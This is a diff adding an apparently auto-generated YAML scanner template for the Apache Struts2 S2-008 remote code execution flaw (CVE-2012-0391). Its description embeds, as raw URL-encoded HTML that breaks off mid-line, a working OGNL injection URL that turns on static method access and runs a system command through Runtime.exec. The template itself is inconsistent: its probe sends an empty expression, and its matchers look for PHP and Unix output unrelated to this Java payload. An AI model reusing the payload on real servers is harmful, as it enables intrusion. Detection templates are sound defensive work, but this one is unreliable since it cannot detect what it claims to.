@@ -1,0 +1,76 @@
+Id:
+VulnIde: 'vuln-Tss-4605'
+Name: '（CVE-2012-0391）s2-008'
+CVEId: 'CVE-2012-0391'
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: '/S2-008/devmode.action?debug=command&expression='
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】（CVE-2012-0391）s2-008
+  
+  【复现要点（语料节选）】
+  %3C!doctype lake%3E%3Ch1 id="fd7ad0d6"%3E（CVE-2012-0391）s2-008%3C/h1%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Ch2 id="772e9434"%3E一、漏洞简介%3C/h2%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cp%3E主要是利用对传入参数没有严格限制，导致多个地方可以执行恶意代码第一种情况其实就是S2-007，在异常处理时的OGNL执行第二种的cookie的方式，虽然在struts2没有对恶意代码进行限制，但是java的webserver（Tomcat），对cookie的名称有较多限制，在传入struts2之前就被处理，从而较为鸡肋第四种需要开启devModedebug模式%3C/p%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Ch2 id="4cc3b3fb"%3E二、漏洞影响%3C/h2%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cp%3E2.1.0 - 2.3.1%3C/p%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Ch2 id="82e09e90"%3E三、复现过程%3C/h2%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cp%3E复现采用的是第四种devMode的debug模式，造成的任意代码执行%3C/p%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Ch3 id="POC"%3EPOC%3C/h3%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cp%3E第一个vulhub给的poc 不好使呀 java.lang.UNIXProcess%3Ca href="/493c1254 "%3E@493c1254 %3C/a%3E %3C/p%3E%3Cp%3E%3Cbr /%3E%3C/p%3E %3Cpre class="brush:bash;toolbar:false"%3Ehttp://localhost:8080/S2-008/devmode.action?debug=command&expression=(%23_memberAccess%5B%22allowStaticMethodAccess%22%5D%3Dtrue%2C%23foo%3Dnew%20java.lang.Boolean%28%22false%22%29%20%2C%23context%5B%22xwork.MethodAccessor.denyMethodExecution%22%5D%3D%23foo%2C@java.lang.Runtime@getRuntime%28%29.exec%28%22open%20%2fApplications%2fCalculator.app%22
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-4953）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=104953
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: （CVE-2012-0391）s2-008
+    Description: |
+      【语料描述】（CVE-2012-0391）s2-008
+      
+      【复现要点（语料节选）】
+      %3C!doctype lake%3E%3Ch1 id="fd7ad0d6"%3E（CVE-2012-0391）s2-008%3C/h1%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Ch2 id="772e9434"%3E一、漏洞简介%3C/h2%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cp%3E主要是利用对传入参数没有严格限制，导致多个地方可以执行恶意代码第一种情况其实就是S2-007，在异常处理时的OGNL执行第二种的cookie的方式，虽然在struts2没有对恶意代码进行限制，但是java的webserver（Tomcat），对cookie的名称有较多限制，在传入struts2之前就被处理，从而较为鸡肋第四种需要开启devModedebug模式%3C/p%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Ch2 id="4cc3b3fb"%3E二、漏洞影响%3C/h2%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cp%3E2.1.0 - 2.3.1%3C/p%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Ch2 id="82e09e90"%3E三、复现过程%3C/h2%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cp%3E复现采用的是第四种devMode的debug模式，造成的任意代码执行%3C/p%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Ch3 id="POC"%3EPOC%3C/h3%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cp%3E第一个vulhub给的poc 不好使呀 java.lang.UNIXProcess%3Ca href="/493c1254 "%3E@493c1254 %3C/a%3E %3C/p%3E%3Cp%3E%3Cbr /%3E%3C/p%3E %3Cpre class="brush:bash;toolbar:false"%3Ehttp://localhost:8080/S2-008/devmode.action?debug=command&expression=(%23_memberAccess%5B%22allowStaticMethodAccess%22%5D%3Dtrue%2C%23foo%3Dnew%20java.lang.Boolean%28%22false%22%29%20%2C%23context%5B%22xwork.MethodAccessor.denyMethodExecution%22%5D%3D%23foo%2C@java.lang.Runtime@getRuntime%28%29.exec%28%22open%20%2fApplications%2fCalculator.app%22
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-4953）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-4953)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-4953). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
